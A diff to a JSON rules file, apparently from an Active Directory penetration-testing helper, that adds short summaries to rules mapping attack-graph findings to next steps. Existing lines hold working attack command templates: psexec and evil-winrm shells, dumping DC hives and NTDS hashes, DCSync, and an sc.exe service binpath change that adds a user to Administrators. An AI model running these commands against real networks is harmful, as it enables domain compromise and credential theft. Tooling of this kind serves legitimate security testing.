@@ -3,6 +3,7 @@
   "id": "dcsync-owned", "tier": "definite", "confidence": "high",
   "match": "ownedDCSync", "require": {"graph": true},
   "text": "{node} is Owned and can DCSync the domain - dump every hash, Administrator first.",
+  "short": "{node} can DCSync - dump every hash",
   "command": "{step.command}",
   "cardId": "v3-ad-14"
  },
@@ -10,6 +11,7 @@
   "id": "path-to-DA-exists", "tier": "definite", "confidence": "high",
   "match": "pathToDA", "require": {"graph": true},
   "text": "You have a path to Domain Admin in {hops.label}: {path}. Follow it step by step on the Paths tab.",
+  "short": "{node} → Domain Admin in {hops.label}",
   "command": "{step.command}",
   "cardId": "v10-ad-paths"
  },
@@ -17,6 +19,7 @@
   "id": "smb-admin-to-psexec", "tier": "definite", "confidence": "high",
   "match": "credProbe", "where": {"protocol": "smb", "result": "admin"},
   "text": "{cred.user} is local admin on {target.name} (Pwn3d! on SMB) - get a SYSTEM shell, then dump the box.",
+  "short": "{cred.user} → SYSTEM shell on {target.name} (local admin)",
   "command": "impacket-psexec {cred.prefix}'<USER>':'<PASS>'@{target.ip}",
   "cardId": "v3-ad-7"
  },
@@ -24,6 +27,7 @@
   "id": "winrm-login-to-shell", "tier": "definite", "confidence": "high",
   "match": "credProbe", "where": {"protocol": "winrm", "result": ["login", "admin"]},
   "text": "{cred.user} can log in to WinRM on {target.name} - evil-winrm gives you a PowerShell shell.",
+  "short": "{cred.user} → WinRM shell on {target.name}",
   "command": "evil-winrm -i {target.ip} -u '<USER>' -p '<PASS>'",
   "cardId": "v6-exp-winrm"
  },
@@ -31,6 +35,7 @@
   "id": "mssql-login-to-xp-cmdshell", "tier": "definite", "confidence": "high",
   "match": "credProbe", "where": {"protocol": "mssql", "result": ["login", "admin"]},
   "text": "{cred.user} can authenticate to MSSQL on {target.name}. The sysadmin role is needed for xp_cmdshell - try anyway, the MSSQL service often runs as an admin account.",
+  "short": "{cred.user} → MSSQL on {target.name}",
   "textByResult": {
    "admin": "{cred.user} is admin on MSSQL at {target.name} (Pwn3d!) - xp_cmdshell works, and the service account's SeImpersonatePrivilege is likely SYSTEM through a Potato."
   },
@@ -42,6 +47,7 @@
   "match": "ownedEdge", "require": {"graph": true},
   "where": {"kinds": ["ForceChangePassword", "GenericAll", "GenericWrite", "WriteDacl", "WriteOwner", "Owns", "AddMember", "AddSelf", "AllExtendedRights"], "toHighValue": true},
   "text": "{node} is Owned and has {edge.kind} over {to}, a high-value account - take it over.",
+  "short": "{node} → {edge.kind} over {to}",
   "command": "{step.command}",
   "cardId": "v3-ad-10"
  },
@@ -49,6 +55,7 @@
   "id": "bh-edge-ReadLAPSPassword", "tier": "definite", "confidence": "high",
   "match": "ownedEdge", "require": {"graph": true}, "where": {"kinds": ["ReadLAPSPassword"]},
   "text": "{node} is Owned and can read the LAPS password of {to} - that is its local Administrator.",
+  "short": "{node} → LAPS password of {to}",
   "command": "{step.command}",
   "cardId": "v3-ad-15b"
  },
@@ -56,6 +63,7 @@
   "id": "bh-edge-ReadGMSAPassword", "tier": "definite", "confidence": "high",
   "match": "ownedEdge", "require": {"graph": true}, "where": {"kinds": ["ReadGMSAPassword"]},
   "text": "{node} is Owned and can read the gMSA password of {to} - nxc prints its NT hash to pass.",
+  "short": "{node} → gMSA password of {to}",
   "command": "{step.command}",
   "cardId": "v10-ad-paths"
  },
@@ -63,6 +71,7 @@
   "id": "backup-operators-member", "tier": "definite", "confidence": "high",
   "match": "ownedMember", "require": {"graph": true}, "where": {"rid": 551, "builtin": true},
   "text": "{node} is Owned and in {to} (Backup Operators): SeBackupPrivilege reads the DC's hives and NTDS - the domain hashes.",
+  "short": "{node} → Backup Operators: dump the DC hives",
   "command": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -M backup_operator",
   "cardId": "v3-wpe-1"
  },
@@ -70,6 +79,7 @@
   "id": "server-operators-member", "tier": "definite", "confidence": "high",
   "match": "ownedMember", "require": {"graph": true}, "where": {"rid": 549, "builtin": true},
   "text": "{node} is Owned and in {to} (Server Operators): it can reconfigure services on a DC - point one at a command that adds you to Administrators, then stop and start it.",
+  "short": "{node} → Server Operators: a service on the DC",
   "command": "sc.exe config vss binpath= \"cmd /c net localgroup administrators <USER> /add\"",
   "cardId": "v3-sa-42b"
  },
@@ -77,6 +87,7 @@
   "id": "account-operators-member", "tier": "definite", "confidence": "high",
   "match": "ownedMember", "require": {"graph": true}, "where": {"rid": 548, "builtin": true},
   "text": "{node} is Owned and in {to} (Account Operators): it can add members to any non-protected group - find one with rights in Paths and add yourself.",
+  "short": "{node} → Account Operators: add yourself to a group",
   "command": "net rpc group addmem '<GROUP>' '<USER>' -U '<DOMAIN>/<USER>%<PASS>' -S $DC_IP",
   "cardId": "v3-sa-42b"
  },
